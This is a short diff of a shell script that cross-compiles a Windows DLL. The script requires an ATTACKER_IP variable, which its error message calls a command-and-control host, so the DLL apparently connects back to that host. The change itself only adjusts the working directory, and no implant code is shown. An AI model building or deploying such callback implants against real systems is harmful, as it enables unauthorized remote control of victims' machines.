@@ -10,7 +10,7 @@
 #
 # The build FAILS without ATTACKER_IP (prevents a silent never-connecting DLL).
 set -euo pipefail
-cd ~/AntiGravity/AgentRed
+cd "$(dirname "$(readlink -f "$0" 2>/dev/null || echo "$0")")"
 : "${ATTACKER_IP:?ERROR: set ATTACKER_IP=<c2 host>, e.g. ATTACKER_IP=\$(ipconfig getifaddr en0) bash build_dll.sh}"
 
 CXX=x86_64-w64-mingw32-g++
